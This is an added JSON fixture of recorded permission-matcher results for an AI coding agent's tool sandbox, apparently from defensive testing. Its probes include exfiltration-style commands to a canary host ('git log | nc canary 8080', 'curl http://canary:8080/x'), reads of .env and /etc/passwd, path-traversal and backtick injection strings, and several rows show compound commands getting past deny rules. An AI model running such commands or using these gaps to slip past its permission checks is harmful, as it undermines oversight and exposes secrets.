@@ -1,0 +1,2911 @@
+{
+  "version": "2.4.3",
+  "observedAt": "2026-11-30T00:58:50.940Z",
+  "sse": {
+    "contentType": "text/event-stream",
+    "firstEvent": "server.connected"
+  },
+  "simpleRunEventTypes": [
+    "session.created",
+    "session.inbox.enqueued",
+    "session.execution.started",
+    "session.instructions.updated",
+    "session.inbox.delivered",
+    "session.step.started",
+    "session.step.first-token",
+    "session.text.started",
+    "session.text.delta",
+    "session.text.ended",
+    "session.step.streamed",
+    "session.step.ended",
+    "session.usage.updated",
+    "session.execution.succeeded"
+  ],
+  "rejectWithoutMessage": {
+    "toolError": {
+      "type": "aborted",
+      "message": "The user declined this tool call"
+    },
+    "terminal": "session.execution.interrupted",
+    "terminalData": {
+      "sessionID": "ses_dd609be56ffecxOwZsCij7J2cS",
+      "reason": "shutdown"
+    }
+  },
+  "matcherRunnerRules": [
+    {
+      "action": "shell",
+      "resource": "git status",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "git status -s",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "git statusx",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "git log",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "python -m pytest",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "python -m pytest tests/ -q",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "git push",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "git push origin main",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "curl",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "curl http://canary:8080/x",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "  git status",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "git  status",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "whoami",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "sudo id",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "nc canary 8080",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "git status; curl x",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "git status && curl http://canary:8080/x",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "git status && git push origin HEAD",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "git log | nc canary 8080",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "shell",
+      "resource": "git diff; whoami",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "shell",
+      "resource": "git status\ncurl x",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "read",
+      "resource": "README.md",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "read",
+      "resource": "/workspace/README.md",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "read",
+      "resource": ".env",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "read",
+      "resource": "a/b/.env",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "read",
+      "resource": "/workspace/.env",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "read",
+      "resource": "config/.env.local",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "read",
+      "resource": ".env.local",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "read",
+      "resource": ".envrc",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "read",
+      "resource": "x.ENV",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "read",
+      "resource": "../etc/passwd",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "read",
+      "resource": "/etc/passwd",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "read",
+      "resource": "/workspace/../etc/passwd",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "external_directory",
+      "resource": "/etc/passwd",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "external_directory",
+      "resource": "/etc/*",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "external_directory",
+      "resource": "/canary/*",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "external_directory",
+      "resource": "../x",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "edit",
+      "resource": "/etc/passwd",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "webfetch",
+      "resource": "http://canary:8080/x",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "websearch",
+      "resource": "q",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "glob",
+      "resource": "*.md",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "question",
+      "resource": "x",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "unknown_action",
+      "resource": "x",
+      "server": "allow",
+      "local": "allow"
+    },
+    {
+      "action": "execute",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "automation_create",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "automation_resume",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "opencode_worktree_create",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "opencode_session_move",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "cd",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "machine_forward",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "machine_copy",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "machine_move",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "generate_image",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    },
+    {
+      "action": "generate_video",
+      "resource": "t3-direct",
+      "server": "deny",
+      "local": "deny"
+    }
+  ],
+  "matcherGlobRules": {
+    "rules": [
+      {
+        "action": "*",
+        "resource": "*",
+        "effect": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "a?c",
+        "effect": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "dir/*",
+        "effect": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "/etc/*",
+        "effect": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "/workspace/abs.txt",
+        "effect": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "foo *",
+        "effect": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "bar*",
+        "effect": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "x.[ab]",
+        "effect": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "*.secret",
+        "effect": "ask"
+      },
+      {
+        "action": "read",
+        "resource": "keep.secret",
+        "effect": "allow"
+      },
+      {
+        "action": "web*",
+        "resource": "*",
+        "effect": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "{a,b}.txt",
+        "effect": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "baz * end",
+        "effect": "deny"
+      },
+      {
+        "action": "edit",
+        "resource": "*/*.py",
+        "effect": "deny"
+      }
+    ],
+    "rows": [
+      {
+        "action": "read",
+        "resource": "abc",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "aXc",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "ac",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "abbc",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "a/c",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "dir/x",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "dir/x/y",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "dir",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "/etc/passwd",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "/workspace/../etc/passwd",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "../etc/passwd",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "/workspace/abs.txt",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "abs.txt",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "./abs.txt",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "x.a",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "x.[ab]",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "read",
+        "resource": "k.secret",
+        "server": "ask",
+        "local": "ask"
+      },
+      {
+        "action": "read",
+        "resource": "keep.secret",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "a.txt",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "{a,b}.txt",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "foo",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "foo x",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "foox",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "shell",
+        "resource": "bar",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "barx",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "bar x",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "baz end",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "shell",
+        "resource": "baz x end",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": " foo x",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "shell",
+        "resource": "foo  x",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "shell",
+        "resource": "foo\tx",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "webfetch",
+        "resource": "x",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "websocket",
+        "resource": "x",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "xweb",
+        "resource": "y",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "edit",
+        "resource": "a.py",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "edit",
+        "resource": "src/a.py",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "edit",
+        "resource": "src/b/a.py",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "edit",
+        "resource": "/abs/a.py",
+        "server": "deny",
+        "local": "deny"
+      },
+      {
+        "action": "READ",
+        "resource": "abc",
+        "server": "allow",
+        "local": "allow"
+      },
+      {
+        "action": "read",
+        "resource": "ABC",
+        "server": "allow",
+        "local": "allow"
+      }
+    ]
+  },
+  "r11": {
+    "rows": [
+      {
+        "resource": "git status; curl x",
+        "effect": "deny",
+        "lastRule": {
+          "action": "shell",
+          "resource": "*",
+          "effect": "deny"
+        }
+      },
+      {
+        "resource": "git status && curl http://canary:8080/x",
+        "effect": "allow",
+        "lastRule": {
+          "action": "shell",
+          "resource": "git status *",
+          "effect": "allow"
+        }
+      },
+      {
+        "resource": "git status; git push origin HEAD",
+        "effect": "deny",
+        "lastRule": {
+          "action": "shell",
+          "resource": "*",
+          "effect": "deny"
+        }
+      },
+      {
+        "resource": "git log | nc canary 8080",
+        "effect": "allow",
+        "lastRule": {
+          "action": "shell",
+          "resource": "git log *",
+          "effect": "allow"
+        }
+      },
+      {
+        "resource": "curl",
+        "effect": "deny",
+        "lastRule": {
+          "action": "shell",
+          "resource": "curl *",
+          "effect": "deny"
+        }
+      },
+      {
+        "resource": "curl http://canary:8080/x",
+        "effect": "deny",
+        "lastRule": {
+          "action": "shell",
+          "resource": "curl *",
+          "effect": "deny"
+        }
+      },
+      {
+        "resource": "git push",
+        "effect": "deny",
+        "lastRule": {
+          "action": "shell",
+          "resource": "git push *",
+          "effect": "deny"
+        }
+      },
+      {
+        "resource": "git status",
+        "effect": "allow",
+        "lastRule": {
+          "action": "shell",
+          "resource": "git status *",
+          "effect": "allow"
+        }
+      },
+      {
+        "resource": "git log",
+        "effect": "allow",
+        "lastRule": {
+          "action": "shell",
+          "resource": "git log *",
+          "effect": "allow"
+        }
+      }
+    ],
+    "trailingStarCoversBareCommand": true,
+    "note": "La valutazione diretta confronta la stringa intera con le regole: nessuno scanner. Un composto che inizia con un comando consentito (`git status && curl …`) corrisponde a `git status *` e risulta allow; con `;` subito dopo il comando (`git status; curl x`) nessuna regola consentita corrisponde e vince `shell *` deny. Le sonde dirette composte restano quindi informative (R29); la tenuta sui composti si misura sugli strumenti (vedi toolPermissionRequests)."
+  },
+  "r38": {
+    "rules": [
+      "* /*",
+      "*=/*",
+      "* \"/*",
+      "* '/*",
+      "*=\"/*",
+      "*='/*",
+      "* ../*",
+      "*=../*",
+      "*/../*",
+      "* .. *",
+      "*=.. *",
+      "* \"..*",
+      "* '..*",
+      "*=\"..*",
+      "*='..*",
+      "* ~*",
+      "*=~*",
+      "*$*",
+      "*`*",
+      "*--output*",
+      "*--no-index*"
+    ],
+    "rows": [
+      {
+        "resource": "git log -- /canary/secret.txt",
+        "effect": "deny",
+        "rule": "* /*"
+      },
+      {
+        "resource": "python -m pytest /canary/writable",
+        "effect": "deny",
+        "rule": "* /*"
+      },
+      {
+        "resource": "python -m pytest --rootdir=/canary/writable",
+        "effect": "deny",
+        "rule": "*=/*"
+      },
+      {
+        "resource": "python -m pytest \"/canary/writable\"",
+        "effect": "deny",
+        "rule": "* \"/*"
+      },
+      {
+        "resource": "python -m pytest '/canary/writable'",
+        "effect": "deny",
+        "rule": "* '/*"
+      },
+      {
+        "resource": "python -m pytest --rootdir=\"/canary/writable\"",
+        "effect": "deny",
+        "rule": "*=\"/*"
+      },
+      {
+        "resource": "python -m pytest --rootdir='/canary/writable'",
+        "effect": "deny",
+        "rule": "*='/*"
+      },
+      {
+        "resource": "python -m pytest ../canary/writable",
+        "effect": "deny",
+        "rule": "* ../*"
+      },
+      {
+        "resource": "python -m pytest -o cache_dir=../canary/writable",
+        "effect": "deny",
+        "rule": "*=../*"
+      },
+      {
+        "resource": "python -m pytest tests/../../canary/writable",
+        "effect": "deny",
+        "rule": "*/../*"
+      },
+      {
+        "resource": "python -m pytest ..",
+        "effect": "deny",
+        "rule": "* .. *"
+      },
+      {
+        "resource": "python -m pytest .. -q",
+        "effect": "deny",
+        "rule": "* .. *"
+      },
+      {
+        "resource": "python -m pytest --rootdir=..",
+        "effect": "deny",
+        "rule": "*=.. *"
+      },
+      {
+        "resource": "python -m pytest -o cache_dir=..",
+        "effect": "deny",
+        "rule": "*=.. *"
+      },
+      {
+        "resource": "python -m pytest \"../canary/writable\"",
+        "effect": "deny",
+        "rule": "* \"..*"
+      },
+      {
+        "resource": "python -m pytest '../canary/writable'",
+        "effect": "deny",
+        "rule": "* '..*"
+      },
+      {
+        "resource": "python -m pytest --rootdir=\"../canary\"",
+        "effect": "deny",
+        "rule": "*=\"..*"
+      },
+      {
+        "resource": "python -m pytest --rootdir='../canary'",
+        "effect": "deny",
+        "rule": "*='..*"
+      },
+      {
+        "resource": "git diff --stat ~/.gitconfig",
+        "effect": "deny",
+        "rule": "* ~*"
+      },
+      {
+        "resource": "python -m pytest --rootdir=~/x",
+        "effect": "deny",
+        "rule": "*=~*"
+      },
+      {
+        "resource": "python -m pytest $HOME",
+        "effect": "deny",
+        "rule": "*$*"
+      },
+      {
+        "resource": "python -m pytest ${HOME}/x",
+        "effect": "deny",
+        "rule": "*$*"
+      },
+      {
+        "resource": "python -m pytest `echo /canary/writable`",
+        "effect": "deny",
+        "rule": "*`*"
+      },
+      {
+        "resource": "git diff --output=/canary/writable/sentinel-a.txt",
+        "effect": "deny",
+        "rule": "*--output*"
+      },
+      {
+        "resource": "git diff --no-index /canary/secret.txt /dev/null",
+        "effect": "deny",
+        "rule": "*--no-index*"
+      },
+      {
+        "resource": "git log /canary/secret.txt",
+        "effect": "deny",
+        "rule": "* /*"
+      },
+      {
+        "resource": "python -m pytest /canary/writable -q",
+        "effect": "deny",
+        "rule": "* /*"
+      },
+      {
+        "resource": "git diff ~/x",
+        "effect": "deny",
+        "rule": "* ~*"
+      },
+      {
+        "resource": "python -m pytest /workspace/tests/test_secrets.py -q",
+        "effect": "deny",
+        "rule": "* /*"
+      },
+      {
+        "resource": "git add /workspace/src/x.py",
+        "effect": "deny",
+        "rule": "* /*"
+      },
+      {
+        "resource": "python -m pytest tests/test_secrets.py -q",
+        "effect": "allow",
+        "rule": "python -m pytest *"
+      },
+      {
+        "resource": "git status",
+        "effect": "allow",
+        "rule": "git status *"
+      },
+      {
+        "resource": "git diff",
+        "effect": "allow",
+        "rule": "git diff *"
+      },
+      {
+        "resource": "git add .",
+        "effect": "allow",
+        "rule": "git add *"
+      },
+      {
+        "resource": "git commit -m \"x\"",
+        "effect": "allow",
+        "rule": "git commit *"
+      },
+      {
+        "resource": "git diff HEAD~1",
+        "effect": "allow",
+        "rule": "git diff *"
+      },
+      {
+        "resource": "git log HEAD~3",
+        "effect": "allow",
+        "rule": "git log *"
+      }
+    ]
+  },
+  "toolInputFields": {
+    "read": {
+      "properties": [
+        "limit",
+        "offset",
+        "path"
+      ],
+      "required": [
+        "path"
+      ]
+    },
+    "write": {
+      "properties": [
+        "content",
+        "path"
+      ],
+      "required": [
+        "path",
+        "content"
+      ]
+    },
+    "edit": {
+      "properties": [
+        "newString",
+        "oldString",
+        "path",
+        "replaceAll"
+      ],
+      "required": [
+        "path",
+        "oldString",
+        "newString"
+      ]
+    },
+    "glob": {
+      "properties": [
+        "hidden",
+        "limit",
+        "path",
+        "pattern"
+      ],
+      "required": [
+        "pattern"
+      ]
+    },
+    "grep": {
+      "properties": [
+        "caseSensitive",
+        "include",
+        "limit",
+        "literal",
+        "path",
+        "pattern"
+      ],
+      "required": [
+        "pattern"
+      ]
+    },
+    "shell": {
+      "properties": [
+        "background",
+        "command",
+        "timeout",
+        "workdir"
+      ],
+      "required": [
+        "command"
+      ]
+    },
+    "webfetch": {
+      "properties": [
+        "format",
+        "timeout",
+        "url"
+      ],
+      "required": [
+        "url"
+      ]
+    }
+  },
+  "toolPermissionRequests": [
+    {
+      "tool": "read",
+      "input": {
+        "path": "README.md"
+      },
+      "server": [
+        {
+          "action": "read",
+          "resource": "README.md"
+        }
+      ],
+      "ours": [
+        {
+          "action": "read",
+          "resource": "README.md"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "read",
+      "input": {
+        "path": "/workspace/README.md"
+      },
+      "server": [
+        {
+          "action": "read",
+          "resource": "README.md"
+        }
+      ],
+      "ours": [
+        {
+          "action": "read",
+          "resource": "README.md"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "read",
+      "input": {
+        "path": "../etc/hostname"
+      },
+      "server": [
+        {
+          "action": "external_directory",
+          "resource": "/etc/*"
+        },
+        {
+          "action": "read",
+          "resource": "/etc/hostname"
+        }
+      ],
+      "ours": [
+        {
+          "action": "external_directory",
+          "resource": "/etc/hostname"
+        },
+        {
+          "action": "read",
+          "resource": "/etc/hostname"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "read",
+      "input": {
+        "path": "/workspace/../etc/hostname"
+      },
+      "server": [
+        {
+          "action": "external_directory",
+          "resource": "/etc/*"
+        },
+        {
+          "action": "read",
+          "resource": "/etc/hostname"
+        }
+      ],
+      "ours": [
+        {
+          "action": "external_directory",
+          "resource": "/etc/hostname"
+        },
+        {
+          "action": "read",
+          "resource": "/etc/hostname"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "read",
+      "input": {
+        "path": "docs/../README.md"
+      },
+      "server": [
+        {
+          "action": "read",
+          "resource": "README.md"
+        }
+      ],
+      "ours": [
+        {
+          "action": "read",
+          "resource": "README.md"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "read",
+      "input": {
+        "path": ".env"
+      },
+      "server": [
+        {
+          "action": "read",
+          "resource": ".env"
+        }
+      ],
+      "ours": [
+        {
+          "action": "read",
+          "resource": ".env"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "read",
+      "input": {
+        "path": "/canary/secret.txt"
+      },
+      "server": [
+        {
+          "action": "external_directory",
+          "resource": "/canary/*"
+        },
+        {
+          "action": "read",
+          "resource": "/canary/secret.txt"
+        }
+      ],
+      "ours": [
+        {
+          "action": "external_directory",
+          "resource": "/canary/secret.txt"
+        },
+        {
+          "action": "read",
+          "resource": "/canary/secret.txt"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "write",
+      "input": {
+        "path": "new.txt",
+        "content": "y"
+      },
+      "server": [
+        {
+          "action": "edit",
+          "resource": "new.txt"
+        }
+      ],
+      "ours": [
+        {
+          "action": "edit",
+          "resource": "new.txt"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "write",
+      "input": {
+        "path": "/tmp/x.txt",
+        "content": "y"
+      },
+      "server": [
+        {
+          "action": "external_directory",
+          "resource": "/tmp/*"
+        },
+        {
+          "action": "edit",
+          "resource": "/tmp/x.txt"
+        }
+      ],
+      "ours": [
+        {
+          "action": "external_directory",
+          "resource": "/tmp/x.txt"
+        },
+        {
+          "action": "edit",
+          "resource": "/tmp/x.txt"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "edit",
+      "input": {
+        "path": "README.md",
+        "oldString": "zzz-non-presente",
+        "newString": "b"
+      },
+      "server": [
+        {
+          "action": "edit",
+          "resource": "README.md"
+        }
+      ],
+      "ours": [
+        {
+          "action": "edit",
+          "resource": "README.md"
+        }
+      ],
+      "status": "failed",
+      "error": "tool.execution: Could not find oldString in README.md. It must match exactly, including whitespace and indentation.",
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "glob",
+      "input": {
+        "pattern": "*.md"
+      },
+      "server": [
+        {
+          "action": "glob",
+          "resource": "*.md"
+        }
+      ],
+      "ours": [
+        {
+          "action": "glob",
+          "resource": "*.md"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "glob",
+      "input": {
+        "pattern": "*",
+        "path": "/etc"
+      },
+      "server": [
+        {
+          "action": "external_directory",
+          "resource": "/etc/*"
+        },
+        {
+          "action": "glob",
+          "resource": "*"
+        }
+      ],
+      "ours": [
+        {
+          "action": "external_directory",
+          "resource": "/etc"
+        },
+        {
+          "action": "glob",
+          "resource": "*"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "glob",
+      "input": {
+        "pattern": "/etc/host*"
+      },
+      "server": [
+        {
+          "action": "glob",
+          "resource": "/etc/host*"
+        }
+      ],
+      "ours": [
+        {
+          "action": "glob",
+          "resource": "/etc/host*"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "grep",
+      "input": {
+        "pattern": "root",
+        "path": "/etc"
+      },
+      "server": [
+        {
+          "action": "external_directory",
+          "resource": "/etc/*"
+        },
+        {
+          "action": "grep",
+          "resource": "root"
+        }
+      ],
+      "ours": [
+        {
+          "action": "external_directory",
+          "resource": "/etc"
+        },
+        {
+          "action": "grep",
+          "resource": "root"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "grep",
+      "input": {
+        "pattern": "root"
+      },
+      "server": [
+        {
+          "action": "grep",
+          "resource": "root"
+        }
+      ],
+      "ours": [
+        {
+          "action": "grep",
+          "resource": "root"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": false,
+      "oursCovered": false,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git status; whoami"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git status && ls /etc"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "ls /etc"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "ls /etc"
+        },
+        {
+          "action": "external_directory",
+          "resource": "/etc"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": true
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git status & whoami"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git status || whoami"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git log -1 | (whoami; id)"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git log -1"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        },
+        {
+          "action": "shell",
+          "resource": "id"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git log -1"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        },
+        {
+          "action": "shell",
+          "resource": "id"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git status\nwhoami"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git status"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "  git   status   -s  "
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "git   status   -s"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "git   status   -s"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "echo $(whoami)"
+      },
+      "server": [
+        {
+          "action": "shell",
+          "resource": "echo $(whoami)"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "ours": [
+        {
+          "action": "shell",
+          "resource": "echo $(whoami)"
+        },
+        {
+          "action": "shell",
+          "resource": "whoami"
+        }
+      ],
+      "status": "success",
+      "error": null,
+      "serverCovered": true,
+      "oursCovered": true,
+      "overApprox": false
+    },
+    {
+      "tool": "shell",
+      "input": {
+        "command": "git status `whoami`"
+      },
+      "server": [
+        {
+          "action": "shell",
